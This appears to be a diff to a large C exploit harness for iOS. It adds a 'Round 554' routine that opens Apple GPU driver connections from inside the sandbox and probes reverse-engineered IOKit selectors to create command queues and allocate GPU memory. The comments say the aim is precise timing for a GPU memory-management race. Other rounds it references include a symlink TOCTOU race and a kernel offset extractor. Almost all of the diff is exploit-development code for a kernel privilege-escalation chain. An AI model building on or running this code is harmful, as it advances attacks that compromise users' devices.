@@ -36994,6 +36994,236 @@ static void r553_vfs_symlink_toctou(void) {
 }
 
 /* ===================================================================
+ * Round 554: AGX Direct Command Submission Probe
+ *
+ * Uses reverse-engineered AGX IOKit selectors (from Asahi Linux/Mesa)
+ * to attempt direct GPU command buffer submission. This gives much
+ * finer timing control than IOSurface for the GMMU race.
+ *
+ * Known AGX selectors (Mesa/Asahi):
+ *   0x08 = CREATE_COMMAND_QUEUE
+ *   0x0A = ALLOCATE_MEM (GPU virtual memory)
+ *   0x1E = SUBMIT_COMMAND_BUFFERS
+ *
+ * This round probes which selectors are accessible from our sandbox
+ * context and characterizes the response format.
+ * =================================================================== */
+static void r554_agx_direct_submit(void) {
+    rlog("=== Round 554: AGX Direct Command Submission Probe ===\n\n");
+
+    typedef mach_port_t io_service_t;
+    typedef mach_port_t io_connect_t;
+
+    io_service_t (*p_IOServiceGetMatchingService)(mach_port_t, CFDictionaryRef) =
+        (io_service_t(*)(mach_port_t, CFDictionaryRef))dlsym(RTLD_DEFAULT, "IOServiceGetMatchingService");
+    CFMutableDictionaryRef (*p_IOServiceMatching)(const char *) =
+        (CFMutableDictionaryRef(*)(const char *))dlsym(RTLD_DEFAULT, "IOServiceMatching");
+    kern_return_t (*p_IOServiceOpen)(io_service_t, task_port_t, uint32_t, io_connect_t *) =
+        (kern_return_t(*)(io_service_t, task_port_t, uint32_t, io_connect_t *))dlsym(RTLD_DEFAULT, "IOServiceOpen");
+    kern_return_t (*p_IOServiceClose)(io_connect_t) =
+        (kern_return_t(*)(io_connect_t))dlsym(RTLD_DEFAULT, "IOServiceClose");
+    kern_return_t (*p_IOConnectCallMethod)(io_connect_t, uint32_t, const uint64_t *, uint32_t,
+        const void *, size_t, uint64_t *, uint32_t *, void *, size_t *) =
+        (kern_return_t(*)(io_connect_t, uint32_t, const uint64_t *, uint32_t,
+        const void *, size_t, uint64_t *, uint32_t *, void *, size_t *))dlsym(RTLD_DEFAULT, "IOConnectCallMethod");
+    kern_return_t (*p_IOConnectCallStructMethod)(io_connect_t, uint32_t,
+        const void *, size_t, void *, size_t *) =
+        (kern_return_t(*)(io_connect_t, uint32_t,
+        const void *, size_t, void *, size_t *))dlsym(RTLD_DEFAULT, "IOConnectCallStructMethod");
+
+    if (!p_IOServiceGetMatchingService || !p_IOServiceMatching) {
+        rlog("SKIP: IOKit symbols not available\n");
+        return;
+    }
+
+    mach_timebase_info_data_t tbi;
+    mach_timebase_info(&tbi);
+
+    /* Step 1: Enumerate GPU services */
+    rlog("Step 1: Enumerate GPU services\n");
+    const char *gpu_services[] = {
+        "AGXAccelerator", "AGXAcceleratorG15X", "AGXAcceleratorG15G",
+        "IOGPU", "IOGPUDevice", "IOGPUFamily",
+        "AGXFirmwareKextRTBuddy", "AGXFirmwareKextG14X",
+        "AppleAGXDevice", "AppleAGXFamily",
+        NULL
+    };
+
+    io_connect_t conns[10] = {0};
+    int conn_count = 0;
+
+    for (int i = 0; gpu_services[i]; i++) {
+        io_service_t svc = p_IOServiceGetMatchingService(0, p_IOServiceMatching(gpu_services[i]));
+        if (!svc) continue;
+        rlog("  Found service: %s\n", gpu_services[i]);
+
+        for (uint32_t type = 0; type < 8; type++) {
+            io_connect_t conn = 0;
+            kern_return_t kr = p_IOServiceOpen(svc, mach_task_self(), type, &conn);
+            if (kr == KERN_SUCCESS && conn) {
+                rlog("    Opened type=%u conn=%d\n", type, conn);
+                if (conn_count < 10) conns[conn_count++] = conn;
+                break; /* One connection per service is enough */
+            }
+        }
+    }
+
+    if (conn_count == 0) {
+        rlog("  No GPU connections available (sandbox restricted)\n");
+        rlog("  This is expected without GPU entitlements\n");
+        rlog("\n=== Round 554 complete ===\n");
+        return;
+    }
+
+    /* Step 2: Probe known AGX selectors on each connection */
+    rlog("\nStep 2: Probe AGX selectors\n");
+
+    struct {
+        uint32_t sel;
+        const char *name;
+    } known_sels[] = {
+        {0x00, "GET_VERSION"},
+        {0x01, "GET_CAPABILITIES"},
+        {0x02, "CREATE_SHARED_MEM"},
+        {0x05, "CREATE_RESOURCE"},
+        {0x06, "DESTROY_RESOURCE"},
+        {0x08, "CREATE_COMMAND_QUEUE"},
+        {0x09, "DESTROY_COMMAND_QUEUE"},
+        {0x0A, "ALLOCATE_MEM"},
+        {0x0B, "FREE_MEM"},
+        {0x0C, "MAP_MEM"},
+        {0x0D, "UNMAP_MEM"},
+        {0x10, "GET_GPU_CONTEXT"},
+        {0x1E, "SUBMIT_COMMAND_BUFFERS"},
+        {0x1F, "WAIT_COMPLETION"},
+        {0x20, "GET_PERF_COUNTERS"},
+        {0x30, "NOTIFICATION_PORT"},
+        {0, NULL}
+    };
+
+    for (int c = 0; c < conn_count; c++) {
+        rlog("\n  Connection %d (port %d):\n", c, conns[c]);
+
+        for (int s = 0; known_sels[s].name; s++) {
+            uint64_t scalar_out[16] = {0};
+            uint32_t scalar_cnt = 16;
+            uint8_t struct_out[256] = {0};
+            size_t struct_sz = sizeof(struct_out);
+
+            /* Try scalar method first */
+            kern_return_t kr = p_IOConnectCallMethod(
+                conns[c], known_sels[s].sel,
+                NULL, 0, NULL, 0,
+                scalar_out, &scalar_cnt,
+                struct_out, &struct_sz);
+
+            if (kr != 0xe00002c2 /* kIOReturnBadArgument */ &&
+                kr != 0xe00002bc /* kIOReturnUnsupported */) {
+                rlog("    [%02x] %-25s kr=0x%08x", known_sels[s].sel, known_sels[s].name, kr);
+                if (kr == KERN_SUCCESS) {
+                    rlog(" scalars=%u", scalar_cnt);
+                    if (scalar_cnt > 0) rlog(" [0]=0x%llx", (unsigned long long)scalar_out[0]);
+                    if (scalar_cnt > 1) rlog(" [1]=0x%llx", (unsigned long long)scalar_out[1]);
+                    if (struct_sz > 0 && struct_sz < 256)
+                        rlog(" struct=%zu bytes", struct_sz);
+                }
+                rlog("\n");
+            }
+        }
+    }
+
+    /* Step 3: Attempt CREATE_COMMAND_QUEUE with minimal args */
+    rlog("\nStep 3: CREATE_COMMAND_QUEUE probe\n");
+    for (int c = 0; c < conn_count; c++) {
+        /* Try with various scalar input counts */
+        for (uint32_t nargs = 0; nargs <= 4; nargs++) {
+            uint64_t args[4] = {0, 0, 0, 0};
+            uint64_t out[16] = {0};
+            uint32_t ocnt = 16;
+            kern_return_t kr = p_IOConnectCallMethod(
+                conns[c], 0x08,
+                args, nargs, NULL, 0,
+                out, &ocnt, NULL, NULL);
+
+            if (kr == KERN_SUCCESS) {
+                rlog("  conn[%d] nargs=%u: SUCCESS! ocnt=%u", c, nargs, ocnt);
+                for (uint32_t i = 0; i < ocnt && i < 4; i++)
+                    rlog(" out[%u]=0x%llx", i, (unsigned long long)out[i]);
+                rlog("\n");
+                rlog("  *** COMMAND QUEUE CREATED ***\n");
+                break;
+            } else if (kr != 0xe00002c2) {
+                rlog("  conn[%d] nargs=%u: kr=0x%08x\n", c, nargs, kr);
+            }
+        }
+
+        /* Also try struct method */
+        uint8_t cmd_in[64] = {0};
+        uint8_t cmd_out[256] = {0};
+        size_t out_sz = sizeof(cmd_out);
+        for (size_t in_sz = 8; in_sz <= 64; in_sz += 8) {
+            kern_return_t kr = p_IOConnectCallStructMethod(
+                conns[c], 0x08, cmd_in, in_sz, cmd_out, &out_sz);
+            if (kr == KERN_SUCCESS) {
+                rlog("  conn[%d] struct in=%zu out=%zu: SUCCESS!\n", c, in_sz, out_sz);
+                for (size_t i = 0; i < out_sz && i < 32; i += 8) {
+                    uint64_t v;
+                    memcpy(&v, cmd_out + i, 8);
+                    rlog("    +%zu: 0x%016llx\n", i, (unsigned long long)v);
+                }
+                break;
+            } else if (kr != 0xe00002c2 && kr != 0xe00002bc) {
+                rlog("  conn[%d] struct in=%zu: kr=0x%08x\n", c, in_sz, kr);
+            }
+        }
+    }
+
+    /* Step 4: ALLOCATE_MEM probe */
+    rlog("\nStep 4: ALLOCATE_MEM probe (selector 0x0A)\n");
+    for (int c = 0; c < conn_count; c++) {
+        /* Try allocating a small GPU memory region */
+        uint64_t alloc_args[] = {
+            4096,  /* size */
+            0x03,  /* flags: read+write */
+            0, 0
+        };
+        uint64_t alloc_out[16] = {0};
+        uint32_t alloc_ocnt = 16;
+        for (uint32_t nargs = 1; nargs <= 4; nargs++) {
+            kern_return_t kr = p_IOConnectCallMethod(
+                conns[c], 0x0A,
+                alloc_args, nargs, NULL, 0,
+                alloc_out, &alloc_ocnt, NULL, NULL);
+
+            if (kr == KERN_SUCCESS) {
+                rlog("  conn[%d] nargs=%u: ALLOCATED! ocnt=%u", c, nargs, alloc_ocnt);
+                for (uint32_t i = 0; i < alloc_ocnt && i < 4; i++)
+                    rlog(" out[%u]=0x%llx", i, (unsigned long long)alloc_out[i]);
+                rlog("\n");
+                break;
+            } else if (kr != 0xe00002c2) {
+                rlog("  conn[%d] nargs=%u: kr=0x%08x\n", c, nargs, kr);
+            }
+        }
+    }
+
+    /* Cleanup */
+    for (int c = 0; c < conn_count; c++) {
+        if (conns[c]) p_IOServiceClose(conns[c]);
+    }
+
+    rlog("\n=== Analysis ===\n");
+    rlog("AGX direct command submission requires the correct selector\n");
+    rlog("argument layout for iOS 27.1. The Asahi Linux reverse engineering\n");
+    rlog("provides the selector numbers, but the exact struct layouts may\n");
+    rlog("differ from macOS. Successful command queue creation + memory\n");
+    rlog("allocation would enable precision-timed GPU memory accesses\n");
+    rlog("for the GMMU TLBI race.\n");
+
+    rlog("\n=== Round 554 complete ===\n");
+}
+
+/* ===================================================================
  * Round 540: On-Device Offset Extractor
  *
  * Uses runtime introspection to discover kernel struct offsets for
@@ -111315,6 +111545,12 @@ new_modes:
             rlog("*** rounds=553: VFS symlink TOCTOU race ***\n\n");
             fflush(stdout);
             r553_vfs_symlink_toctou();
+            goto done;
+        }
+        if (rounds == 554) {
+            rlog("*** rounds=554: AGX direct command submission probe ***\n\n");
+            fflush(stdout);
+            r554_agx_direct_submit();
             goto done;
         }
         if (rounds == 550) {
